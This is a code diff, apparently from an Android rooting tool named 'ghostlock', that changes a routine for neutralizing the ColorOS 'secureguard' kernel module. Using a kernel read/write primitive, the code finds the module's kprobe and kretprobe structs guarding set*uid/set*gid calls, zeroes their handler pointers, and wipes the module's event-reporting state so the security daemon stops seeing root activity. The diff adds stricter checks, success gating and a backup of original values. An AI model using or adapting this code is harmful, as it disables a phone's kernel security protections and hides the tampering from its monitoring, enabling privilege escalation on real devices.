@@ -136,6 +136,24 @@ static const uint64_t sg_mem_off_fallbacks[] = {0x180, 0x200, 0x1a0};
  * Override with GHOSTLOCK_SG_MIN_ZEROED for a different .ko revision. */
 #define SG_EXPECTED_MIN_ZEROED 21
 
+/* AUDIT R42: minimum matched kprobe+kretprobe struct count for success. */
+#define SG_EXPECTED_MIN_STRUCTS 21
+
+// AUDIT R42: backup file for original pointers/values before zeroing.
+#define SG_BACKUP_PATH "/data/local/tmp/ghostlock_sg_backup.txt"
+#define SG_BACKUP_MAX 160
+
+struct sg_backup_entry {
+  uint64_t addr;
+  uint64_t orig;
+  char label[32];
+  int is_bss;
+};
+
+static struct sg_backup_entry sg_backup[SG_BACKUP_MAX];
+static int sg_backup_count;
+static int sg_backup_dropped;
+
 struct sg_regions {
   uint64_t text_base;
   uint32_t text_size;
@@ -189,7 +207,8 @@ static uint64_t sg_find_module_struct(int fd, const char *name) {
  * both be present and non-zero. Init regions (4..6) are freed after load and
  * read as NULL. */
 static int sg_mem_entries_valid(const uint64_t bases[MOD_MEM_NUM_TYPES],
-                                const uint32_t sizes[MOD_MEM_NUM_TYPES]) {
+                                const uint32_t sizes[MOD_MEM_NUM_TYPES],
+                                uint64_t mod) {
   for (int i = 0; i < MOD_MEM_NUM_TYPES; i++) {
     if (bases[i] == 0 && sizes[i] == 0) {
       continue; /* freed init region — fine */
@@ -205,6 +224,15 @@ static int sg_mem_entries_valid(const uint64_t bases[MOD_MEM_NUM_TYPES],
       !sizes[MOD_DATA]) {
     return 0;
   }
+  // AUDIT R42: text and data must be distinct mappings and struct module
+  // itself must live inside MOD_DATA [data_base, data_base+data_size).
+  if (bases[MOD_TEXT] == bases[MOD_DATA]) {
+    return 0;
+  }
+  uint64_t data_end = bases[MOD_DATA] + (uint64_t)sizes[MOD_DATA];
+  if (data_end < bases[MOD_DATA] || mod < bases[MOD_DATA] || mod >= data_end) {
+    return 0;
+  }
   return 1;
 }
 
@@ -213,13 +241,21 @@ static int sg_try_read_mem(int fd, uint64_t mod, uint64_t mem_off,
                            struct sg_regions *out) {
   uint64_t bases[MOD_MEM_NUM_TYPES];
   uint32_t sizes[MOD_MEM_NUM_TYPES];
+  // AUDIT R42: use kernel_read_data and require exact 8-byte reads.
   for (int i = 0; i < MOD_MEM_NUM_TYPES; i++) {
-    bases[i] = kernel_read64(fd, mod + mem_off + (uint64_t)i * MOD_MEM_STRIDE);
-    uint64_t sz =
-        kernel_read64(fd, mod + mem_off + (uint64_t)i * MOD_MEM_STRIDE + 8);
-    sizes[i] = (uint32_t)sz;
+    uint64_t bval = 0;
+    uint64_t sval = 0;
+    uintptr_t addr = (uintptr_t)(mod + mem_off + (uint64_t)i * MOD_MEM_STRIDE);
+    if (kernel_read_data(fd, addr, &bval, 8) != 8 ||
+        kernel_read_data(fd, addr + 8, &sval, 8) != 8) {
+      pr_warning("sg: mem[%d] kernel_read_data failed at off=0x%llx "
+                 "(errno=%d)\n", i, (unsigned long long)mem_off, errno);
+      return 0;
+    }
+    bases[i] = bval;
+    sizes[i] = (uint32_t)sval;
   }
-  if (!sg_mem_entries_valid(bases, sizes)) {
+  if (!sg_mem_entries_valid(bases, sizes, mod)) {
     pr_warning("sg: mem[] @ off=0x%llx FAILED validation:\n",
                (unsigned long long)mem_off);
     for (int i = 0; i < MOD_MEM_NUM_TYPES; i++) {
@@ -256,6 +292,62 @@ static int sg_ptr_in_kimage(uint64_t v) {
   return kaslr_done && v >= kaslr_base && v < kaslr_base + SG_KIMAGE_SPAN;
 }
 
+// AUDIT R42: module TEXT only (never data/rodata) for executable callbacks.
+static int sg_ptr_in_module_text(const struct sg_regions *r, uint64_t v) {
+  return sg_ptr_in_region(v, r->text_base, r->text_size);
+}
+
+// AUDIT R42: record original slot value in static array AND flush to backup
+// file BEFORE the corresponding zero-write happens. File write errors never
+// affect control flow.
+static void sg_backup_flush_file(void) {
+  int fd = open(SG_BACKUP_PATH, O_WRONLY | O_CREAT | O_TRUNC | O_NOFOLLOW | O_CLOEXEC, 0644);
+  if (fd < 0) {
+    return; /* write failure does not affect neutralization flow */
+  }
+  for (int i = 0; i < sg_backup_count; i++) {
+    char line[128];
+    int n = snprintf(line, sizeof(line), "0x%016llx 0x%016llx %s\n",
+                     (unsigned long long)sg_backup[i].addr,
+                     (unsigned long long)sg_backup[i].orig, sg_backup[i].label);
+    if (n <= 0) {
+      continue;
+    }
+    size_t len = (size_t)n < sizeof(line) ? (size_t)n : sizeof(line) - 1;
+    size_t off = 0;
+    while (off < len) {
+      ssize_t w = write(fd, line + off, len - off);
+      if (w < 0 && errno == EINTR) {
+        continue;
+      }
+      if (w <= 0) {
+        break;
+      }
+      off += (size_t)w;
+    }
+  }
+  close(fd);
+}
+
+static void sg_backup_record(uint64_t addr, uint64_t orig, const char *what,
+                             int is_bss) {
+  for (int i = 0; i < sg_backup_count; i++) {
+    if (sg_backup[i].addr == addr) {
+      return; /* already backed up original value */
+    }
+  }
+  if (sg_backup_count >= SG_BACKUP_MAX) {
+    sg_backup_dropped++;
+    return;
+  }
+  struct sg_backup_entry *e = &sg_backup[sg_backup_count++];
+  e->addr = addr;
+  e->orig = orig;
+  e->is_bss = is_bss;
+  snprintf(e->label, sizeof(e->label), "%s", what);
+  sg_backup_flush_file();
+}
+
 /* GHOSTLOCK_SG_DRYRUN=1: detect + log everything but write NOTHING (used to
  * bisect whether the zeroing itself causes side effects). */
 static int sg_dryrun(void) {
@@ -268,6 +360,8 @@ static int sg_dryrun(void) {
  * zero (audit 2026-08-18: pwrite success alone does not prove the write
  * landed — the bin_buffer could have silently failed to retarget). */
 static int sg_zero64(int fd, uint64_t addr, uint64_t was, const char *what) {
+  // AUDIT R42: back up original pointer BEFORE any zero write.
+  sg_backup_record(addr, was, what, 0);
   if (sg_dryrun()) {
     pr_info("sg: [DRYRUN] would zero %-14s @ %016llx (was %016llx)\n", what,
             (unsigned long long)addr, (unsigned long long)was);
@@ -289,8 +383,8 @@ static int sg_zero64(int fd, uint64_t addr, uint64_t was, const char *what) {
     fsync(STDERR_FILENO);
     return 0;
   }
-  pr_info("sg: zeroed %-20s @ %016llx (was %016llx)\n", what,
-          (unsigned long long)addr, (unsigned long long)was);
+  pr_success("sg: zeroed %-20s @ %016llx (was %016llx)\n", what,
+             (unsigned long long)addr, (unsigned long long)was);
   fsync(STDERR_FILENO);
   return 1;
 }
@@ -299,11 +393,14 @@ static int sg_zero64(int fd, uint64_t addr, uint64_t was, const char *what) {
  * Scan the MOD_DATA region for the 21 kprobe/kretprobe structs and zero
  * their handlers. Returns number of handler pointers zeroed.
  */
-static int sg_scan_and_zero_handlers(int fd, const struct sg_regions *r) {
+static int sg_scan_and_zero_handlers(int fd, const struct sg_regions *r,
+                                     int *out_n_structs,
+                                     int *out_failed_chunks) {
   unsigned char buf[SG_CHUNK];
   int n_zeroed = 0;
   int n_kprobe = 0;
   int n_kretprobe = 0;
+  int failed_chunks = 0;
 
   pr_info("sg: scanning data region %016llx..%016llx (%u bytes)\n",
           (unsigned long long)r->data_base,
@@ -321,11 +418,16 @@ static int sg_scan_and_zero_handlers(int fd, const struct sg_regions *r) {
       want = (size_t)(region_end - chunk);
     }
     ssize_t n = kernel_read_data(fd, (uintptr_t)chunk, buf, want);
-    if (n <= 0) {
-      pr_warning("sg: data chunk read @ %016llx failed n=%zd\n",
-                 (unsigned long long)chunk, n);
+    if (n != (ssize_t)want) {
+      // AUDIT R42: count short/failed chunk reads; success requires zero.
+      failed_chunks++;
+      pr_warning("sg: data chunk read @ %016llx failed n=%zd want=%zu "
+                 "(failed_chunks=%d)\n",
+                 (unsigned long long)chunk, n, want, failed_chunks);
       fsync(STDERR_FILENO);
-      continue;
+      if (n <= 0) {
+        continue;
+      }
     }
     for (ssize_t off = 0; off + 0x90 <= n; off += 8) {
       uint64_t p = chunk + (uint64_t)off;
@@ -353,14 +455,15 @@ static int sg_scan_and_zero_handlers(int fd, const struct sg_regions *r) {
         continue;
       }
 
-      if (sg_ptr_in_region(pre, r->text_base, r->text_size)) {
+      if (sg_ptr_in_module_text(r, pre)) {
         /* Plain kprobe (8 × set*uid/set*gid syscalls): pre_handler is a
          * module function (handler_pre / oplus_root_check_pre_handler...).
          * NULL pre/post are skipped by the kernel handler — safe to zero. */
         if (pre != 0) {
           n_zeroed += sg_zero64(fd, p + KPROBE_PRE_OFF, pre, "kprobe.pre");
         }
-        if (post != 0 && sg_ptr_in_module_regions(r, post)) {
+        // AUDIT R42: post handler must point into module text.
+        if (post != 0 && sg_ptr_in_module_text(r, post)) {
           n_zeroed += sg_zero64(fd, p + KPROBE_POST_OFF, post, "kprobe.post");
         }
         n_kprobe++;
@@ -376,12 +479,13 @@ static int sg_scan_and_zero_handlers(int fd, const struct sg_regions *r) {
         uint64_t handler, entry;
         memcpy(&handler, buf + off + KRETPROBE_HANDLER_OFF, 8);
         memcpy(&entry, buf + off + KRETPROBE_ENTRY_OFF, 8);
-        if (handler != 0 && sg_ptr_in_module_regions(r, handler)) {
+        // AUDIT R42: handler/entry callbacks must point into module text.
+        if (handler != 0 && sg_ptr_in_module_text(r, handler)) {
           n_zeroed +=
               sg_zero64(fd, p + KRETPROBE_HANDLER_OFF, handler,
                         "kretprobe.handler");
         }
-        if (entry != 0 && sg_ptr_in_module_regions(r, entry)) {
+        if (entry != 0 && sg_ptr_in_module_text(r, entry)) {
           n_zeroed +=
               sg_zero64(fd, p + KRETPROBE_ENTRY_OFF, entry, "kretprobe.entry");
         }
@@ -404,8 +508,8 @@ static int sg_scan_and_zero_handlers(int fd, const struct sg_regions *r) {
         memcpy(&handler, buf + off + KRETPROBE_HANDLER_OFF, 8);
         memcpy(&entry, buf + off + KRETPROBE_ENTRY_OFF, 8);
         if (addr == 0 && sym == 0 && koff == 0 && pre == 0 && post == 0 &&
-            sg_ptr_in_region(handler, r->text_base, r->text_size) &&
-            sg_ptr_in_region(entry, r->text_base, r->text_size)) {
+            sg_ptr_in_module_text(r, handler) &&
+            sg_ptr_in_module_text(r, entry)) {
           pr_info("sg: unregistered kretprobe @ %016llx addr=%016llx "
                   "handler=%016llx entry=%016llx\n",
                   (unsigned long long)p, (unsigned long long)addr,
@@ -452,68 +556,78 @@ static int sg_scan_and_zero_handlers(int fd, const struct sg_regions *r) {
                n_kprobe, n_kretprobe, n_zeroed);
   }
   fsync(STDERR_FILENO);
+  if (out_n_structs) {
+    *out_n_structs = n_kprobe + n_kretprobe;
+  }
+  if (out_failed_chunks) {
+    *out_failed_chunks = failed_chunks;
+  }
   return n_zeroed;
 }
 
 /* Zero the .bss reporting state. Gated on a content check: the current .ko
- * guarantees harden_init_succeed == 1 at data+0x74 after module init — if
- * that doesn't read 1, the .ko on disk differs from ours and we skip rather
- * than scribble on .data. */
-static void sg_zero_report_state(int fd, const struct sg_regions *r) {
+ * places harden_init_succeed == 1 at data+0x74 after module init.
+ * AUDIT R42: returns 1 only when all report-state fields verified zero.
+ */
+static int sg_zero_report_state(int fd, const struct sg_regions *r) {
   /* A/B gate for the swordfish-contract hypothesis (audit 2026-08-18):
-   * the kevent reporting state (.bss flag/pid) may be load-bearing for the
-   * ColorOS Athena/Swordfish launch pipeline — with
-   * GHOSTLOCK_SG_KEEP_REPORT=1 we neutralize the handlers (no kill) but
-   * KEEP the reporting state so the userspace security daemon still sees
-   * events. Default (unset) keeps the proven run168+ behavior. */
+   * GHOSTLOCK_SG_KEEP_REPORT=1 keeps reporting state intentionally. */
   {
     char *keep = getenv("GHOSTLOCK_SG_KEEP_REPORT");
     if (keep && keep[0] == '1') {
-      pr_info("sg: GHOSTLOCK_SG_KEEP_REPORT=1 — keeping kevent report "
-              "state (handlers still zeroed)\n");
+      pr_warning("sg: GHOSTLOCK_SG_KEEP_REPORT=1 — keeping kevent report "
+                 "state (handlers still zeroed)\n");
       fsync(STDERR_FILENO);
-      return;
+      return 1;
     }
   }
   uint64_t init_ok = kernel_read64(fd, r->data_base + SG_BSS_INIT_OK_OFF);
-  pr_info("sg: harden_init_succeed @ %016llx reads 0x%016llx%s\n",
-          (unsigned long long)(r->data_base + SG_BSS_INIT_OK_OFF),
-          (unsigned long long)init_ok,
-          (init_ok & 0xff) == 1 ? " (layout confirmed)" : "");
+  pr_warning("sg: harden_init_succeed @ %016llx reads 0x%016llx%s\n",
+             (unsigned long long)(r->data_base + SG_BSS_INIT_OK_OFF),
+             (unsigned long long)init_ok,
+             (init_ok & 0xff) == 1 ? " (layout confirmed)" : "");
   fsync(STDERR_FILENO);
   if ((init_ok & 0xff) != 1) {
     pr_warning("sg: .bss layout check failed — skipping report-state zeroing "
                "(handlers already neutralized)\n");
     fsync(STDERR_FILENO);
-    return;
+    return 0;
   }
   if (sg_dryrun()) {
     pr_info("sg: [DRYRUN] would zero keventupload_flag/kevent_pid/"
             "harden_init_succeed in .bss\n");
     fsync(STDERR_FILENO);
-    return;
+    return 1;
   }
-  /*
-   * AUDIT M (2026-12-05): verify each .bss write with a read-back, like
-   * sg_zero64() does for the handler pointers. Previously a silently failed
-   * write produced a "zeroed ..." log line and the caller never learned.
-   *
-   * AUDIT O-1 (round 4, 2026-12-12): the read-backs used kernel_read64() (8
-   * bytes) to verify 4-byte and 1-byte writes. That silently included the
-   * neighbouring fields in the comparison: at +0x74 the check covered
-   * +0x75..+0x7b, which are unrelated .bss bytes. It passes today only because
-   * those bytes happen to be zero — a false failure waiting to happen (a
-   * spurious "write did not land" would make an operator think neutralization
-   * was incomplete). Read back EXACTLY the width that was written.
-   */
+
+  // AUDIT R42: back up original .bss values before zeroing them too.
+  uint32_t orig_flag = 0, orig_pid = 0;
+  uint8_t orig_init = 0;
+  if (kernel_read_data(fd, r->data_base + SG_BSS_FLAG_OFF, &orig_flag, 4) == 4) {
+    sg_backup_record(r->data_base + SG_BSS_FLAG_OFF, (uint64_t)orig_flag,
+                     "bss.kevent_flag", 1);
+  }
+  if (kernel_read_data(fd, r->data_base + SG_BSS_PID_OFF, &orig_pid, 4) == 4) {
+    sg_backup_record(r->data_base + SG_BSS_PID_OFF, (uint64_t)orig_pid,
+                     "bss.kevent_pid", 1);
+  }
+  if (kernel_read_data(fd, r->data_base + SG_BSS_INIT_OK_OFF, &orig_init, 1) == 1) {
+    sg_backup_record(r->data_base + SG_BSS_INIT_OK_OFF, (uint64_t)orig_init,
+                     "bss.harden_init_ok", 1);
+  }
+
+  int ok_flag = 0;
+  int ok_pid = 0;
+  int ok_init = 0;
   uint32_t z32 = 0;
   uint32_t chk32 = 0xffffffffu;
   if (kernel_write_data(fd, r->data_base + SG_BSS_FLAG_OFF, &z32, 4) == 4) {
     chk32 = 0xffffffffu;
     if (kernel_read_data(fd, r->data_base + SG_BSS_FLAG_OFF, &chk32, 4) == 4 &&
         chk32 == 0) {
-      pr_info("sg: zeroed keventupload_flag @ %016llx\n",
-              (unsigned long long)(r->data_base + SG_BSS_FLAG_OFF));
+      ok_flag = 1;
+      pr_success("sg: zeroed keventupload_flag @ %016llx\n",
+                 (unsigned long long)(r->data_base + SG_BSS_FLAG_OFF));
     } else {
       pr_warning("sg: keventupload_flag write did not land @ %016llx "
                  "(readback=%08x)\n",
@@ -529,8 +643,9 @@ static void sg_zero_report_state(int fd, const struct sg_regions *r) {
     chk32 = 0xffffffffu;
     if (kernel_read_data(fd, r->data_base + SG_BSS_PID_OFF, &chk32, 4) == 4 &&
         chk32 == 0) {
-      pr_info("sg: zeroed kevent_pid @ %016llx\n",
-              (unsigned long long)(r->data_base + SG_BSS_PID_OFF));
+      ok_pid = 1;
+      pr_success("sg: zeroed kevent_pid @ %016llx\n",
+                 (unsigned long long)(r->data_base + SG_BSS_PID_OFF));
     } else {
       pr_warning("sg: kevent_pid write did not land @ %016llx (readback=%08x)\n",
                  (unsigned long long)(r->data_base + SG_BSS_PID_OFF), chk32);
@@ -546,8 +661,9 @@ static void sg_zero_report_state(int fd, const struct sg_regions *r) {
   if (kernel_write_data(fd, r->data_base + SG_BSS_INIT_OK_OFF, &z8, 1) == 1) {
     if (kernel_read_data(fd, r->data_base + SG_BSS_INIT_OK_OFF, &chk8, 1) == 1 &&
         chk8 == 0) {
-      pr_info("sg: zeroed harden_init_succeed @ %016llx\n",
-              (unsigned long long)(r->data_base + SG_BSS_INIT_OK_OFF));
+      ok_init = 1;
+      pr_success("sg: zeroed harden_init_succeed @ %016llx\n",
+                 (unsigned long long)(r->data_base + SG_BSS_INIT_OK_OFF));
     } else {
       pr_warning("sg: harden_init_succeed write did not land @ %016llx "
                  "(readback=%02x)\n",
@@ -559,12 +675,12 @@ static void sg_zero_report_state(int fd, const struct sg_regions *r) {
                (unsigned long long)(r->data_base + SG_BSS_INIT_OK_OFF));
     fsync(STDERR_FILENO);
   }
+  // AUDIT R42: return verified success of all three report-state fields.
+  return (ok_flag && ok_pid && ok_init) ? 1 : 0;
 }
 
 int neutralize_secureguard(int fd) {
-  /* 1. Locate the struct module via the in-kernel modules list walk.
-   * (/proc/modules and /proc/kallsyms addresses are masked by ColorOS
-   * even for root — verified live.) */
+  /* 1. Locate the struct module via the in-kernel modules list walk. */
   uint64_t mod = sg_find_module_struct(fd, SECUREGUARD_MOD_NAME);
   if (!mod) {
     pr_warning("sg: module %s not found via module-list walk\n",
@@ -603,27 +719,20 @@ int neutralize_secureguard(int fd) {
           (unsigned long long)r.rodata_base, r.rodata_size);
   fsync(STDERR_FILENO);
 
-  /* 3. Structurally detect and zero the kprobe/kretprobe handlers.
-   * GHOSTLOCK_SG_KEEP_HANDLERS=1 is the inverse A/B mode: preserve every
-   * hook and only test the separate .bss report-state writes. */
+  /* 3. Structurally detect and zero the kprobe/kretprobe handlers. */
   int zeroed = 0;
+  int n_structs = 0;
+  int failed_chunks = 0;
   char *keep_handlers = getenv("GHOSTLOCK_SG_KEEP_HANDLERS");
-  if (keep_handlers && keep_handlers[0] == '1') {
-    pr_info("sg: GHOSTLOCK_SG_KEEP_HANDLERS=1 — preserving handler pointers\n");
+  int skip_handlers = keep_handlers && keep_handlers[0] == '1';
+  if (skip_handlers) {
+    pr_warning("sg: GHOSTLOCK_SG_KEEP_HANDLERS=1 — preserving handler pointers "
+               "(hooks cannot pass gate; .bss will NOT be written)\n");
     fsync(STDERR_FILENO);
   } else {
-    zeroed = sg_scan_and_zero_handlers(fd, &r);
+    zeroed = sg_scan_and_zero_handlers(fd, &r, &n_structs, &failed_chunks);
   }
 
-  /* 4. Zero the netlink report state (.bss), content-gated. */
-  sg_zero_report_state(fd, &r);
-
-  /*
-   * AUDIT H-1 (2026-12-05): success means "the hooks are actually gone", not
-   * "we zeroed at least one pointer". A single surviving kretprobe can still
-   * kill the root process, so require the configured floor and say plainly
-   * when we did not reach it.
-   */
   int expect = SG_EXPECTED_MIN_ZEROED;
   {
     char *e = getenv("GHOSTLOCK_SG_MIN_ZEROED");
@@ -634,15 +743,50 @@ int neutralize_secureguard(int fd) {
       }
     }
   }
-  if (zeroed < expect) {
-    pr_warning("sg: NEUTRALIZATION INCOMPLETE — zeroed %d (need >=%d); "
-               "some secureguard hooks remain ACTIVE\n",
-               zeroed, expect);
+
+  // AUDIT R42: hook success requires complete scan + >=21 structs + zeroed floor.
+  int hooks_ok = (!skip_handlers && failed_chunks == 0 &&
+                  n_structs >= SG_EXPECTED_MIN_STRUCTS && zeroed >= expect);
+  pr_warning("sg: hook zero summary: n_structs=%d (>= %d required) "
+             "failed_chunks=%d zeroed=%d (>= %d required) hooks_ok=%d\n",
+             n_structs, SG_EXPECTED_MIN_STRUCTS, failed_chunks, zeroed, expect,
+             hooks_ok);
+  fsync(STDERR_FILENO);
+
+  /* 4. Zero the netlink report state (.bss) ONLY AFTER hooks verified clean. */
+  int report_ok = 0;
+  if (hooks_ok) {
+    report_ok = sg_zero_report_state(fd, &r);
+  } else {
+    pr_warning("sg: hooks NOT verified clean — skipping .bss report-state "
+               "writes entirely\n");
+    fsync(STDERR_FILENO);
+  }
+
+  int n_bss_backups = 0;
+  for (int i = 0; i < sg_backup_count; i++) {
+    if (sg_backup[i].is_bss) {
+      n_bss_backups++;
+    }
+  }
+  pr_warning("sg: original-value backups summary: total=%d (handler=%d bss=%d "
+             "dropped=%d) saved at %s (mode 0644, also in static sg_backup[])\n",
+             sg_backup_count, sg_backup_count - n_bss_backups, n_bss_backups,
+             sg_backup_dropped, SG_BACKUP_PATH);
+  fsync(STDERR_FILENO);
+
+  int ok = hooks_ok && report_ok;
+  if (!ok) {
+    pr_warning("sg: NEUTRALIZATION INCOMPLETE — hooks_ok=%d report_ok=%d "
+               "n_structs=%d failed_chunks=%d zeroed=%d (expect >=%d); some "
+               "secureguard hooks may remain ACTIVE\n",
+               hooks_ok, report_ok, n_structs, failed_chunks, zeroed, expect);
     fsync(STDERR_FILENO);
     return 0;
   }
-  pr_info("sg: neutralization complete — zeroed %d (>=%d) handler pointers\n",
-          zeroed, expect);
+  pr_success("sg: neutralization complete — n_structs=%d failed_chunks=0 "
+             "zeroed=%d (>=%d) and report state zeroed\n",
+             n_structs, zeroed, expect);
   fsync(STDERR_FILENO);
   return 1;
 }
